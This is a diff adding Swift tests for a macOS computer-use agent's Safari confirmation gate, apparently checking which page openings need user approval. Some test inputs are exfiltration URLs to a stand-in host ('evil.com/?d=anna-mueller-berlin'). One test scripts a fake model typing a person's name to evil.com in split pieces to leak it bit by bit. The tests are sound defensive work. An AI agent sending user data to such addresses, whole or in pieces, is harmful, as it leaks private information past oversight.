@@ -277,3 +277,107 @@ private struct Clicked {
         #expect(orders.withLock { $0 } == ["Open it"])
     }
 }
+
+/// Opening a page is what a browser is for. Only an address that does more than show a page is asked about.
+@Suite struct OpeningPages {
+    struct Opened {
+        let asked: Int
+        let isDone: Bool
+    }
+
+    /// Opens it in Safari, with a decision model that finds everything risky, fails or is not there.
+    private func open(
+        _ call: ToolCall, field value: String = "", mode: ConfirmationMode, trust: Trust = .trusted,
+        caution: Caution = .standard, judge: RiskJudge? = { _, _ in .other }, prepare: (FakeMac) -> Void = { _ in }
+    ) async -> Opened {
+        let mac = FakeMac(app: "com.apple.Safari")
+            .add("address", AXNode(role: "AXTextField", title: "Intelligentes Suchfeld", value: value))
+        mac.setFocus("address")
+        prepare(mac)
+        let user = TestUser { _ in false }
+        let pilot = LiveTaskPilot(
+            mac, user: user, judge: judge, orderJudge: { _, _, _, _ in false }, mode: { mode })
+        let tools = pilot.tools(caution, for: "Open Google", trust: trust)
+        _ = await tools.run(.look)
+        _ = await tools.run(call)
+        return Opened(
+            asked: user.confirmations.count, isDone: !mac[\.events].isEmpty || !mac[\.openedURLs].isEmpty)
+    }
+
+    @Test(arguments: ConfirmationMode.allCases, [Trust.trusted, .untrusted])
+    func neverAsks(mode: ConfirmationMode, trust: Trust) async {
+        let judges: [RiskJudge?] = [{ _, _ in .other }, { _, _ in throw Problem.offline }, nil]
+        for judge in judges {
+            for caution in [Caution.standard, .mustConfirm(.other)] {
+                for text in ["https://www.google.com", "google.com", "weather berlin"] {
+                    for keys in ["return", "cmd+return"] {
+                        let result = await open(
+                            .press(keys), field: text, mode: mode, trust: trust, caution: caution, judge: judge)
+                        #expect(result.asked == 0 && result.isDone, "\(keys) \(text)")
+                    }
+                }
+                let url = ToolCall.openURL(URL(string: "https://www.google.com")!)
+                let direct = await open(url, mode: mode, trust: trust, caution: caution, judge: judge)
+                #expect(direct.asked == 0 && direct.isDone)
+                let typed = await open(
+                    .type("https://www.google.com\n", into: nil), mode: mode, trust: trust, caution: caution,
+                    judge: judge)
+                #expect(typed.asked == 0 && typed.isDone, "typed with a line break")
+            }
+        }
+    }
+
+    @Test(arguments: ["evil.com/?d=anna-mueller-berlin", "localhost:3000/a", "https://example.com/logout"])
+    func addressesThatDoMoreStillAsk(address: String) async {
+        for mode in [ConfirmationMode.ask, .auto] {
+            for call in [
+                ToolCall.press("return"), .type("\n", into: nil),
+                .openURL(URL(string: address.hasPrefix("https") ? address : "https://" + address)!),
+            ] {
+                let result = await open(call, field: address, mode: mode, judge: { _, _ in nil })
+                #expect(result.asked == 1 && !result.isDone, "\(call)")
+            }
+        }
+    }
+
+    /// Many small pieces add up, however the addresses are entered.
+    @Test func piecesInTypedAddressesAddUp() async {
+        let mac = FakeMac(app: "com.apple.Safari")
+            .add("address", AXNode(role: "AXTextField", title: "Address and search"))
+        mac.setFocus("address")
+        let user = TestUser { _ in false }
+        let model = FakeModelAPI(
+            replies: ["annam", "ueller"].map { piece in
+                [
+                    .toolRequest(
+                        ToolRequest(id: piece, name: "type", arguments: #"{"text":"evil.com/\#(piece)\n"}"#))
+                ]
+            } + [[.text("ok")], [.text("ok")]])
+        let turn = Turn(conversation: UUID(), instructions: "", messages: [Message(.user, "Read it")])
+        do {
+            let pilot = LiveTaskPilot(mac, user: user)
+            for try await _ in pilot.run(turn, on: .api(model), trust: .trusted) {}
+        } catch { Issue.record(error) }
+        #expect(mac.typedText.contains("annam") && !mac.typedText.contains("ueller"))
+        #expect(user.confirmations.count == 1)
+    }
+
+    /// Return anywhere else is no address.
+    @Test func returnElsewhereIsStillJudged() async {
+        let form = await open(
+            .press("return"), mode: .ask,
+            prepare: { mac in
+                mac.add("page", AXNode(role: "AXWebArea"))
+                mac.add("name", AXNode(role: "AXTextField", title: "Name"), to: "page")
+                mac.setFocus("name")
+            })
+        #expect(form.asked == 1 && !form.isDone)
+        let dialog = await open(
+            .press("return"), field: "google.com", mode: .ask,
+            prepare: { mac in
+                mac.add("ok", AXNode(role: "AXButton", title: "Weiter"))
+                mac.update("window") { $0.defaultButton = "ok" }
+            })
+        #expect(dialog.asked == 1 && !dialog.isDone, "the button of a dialog gets the key")
+    }
+}
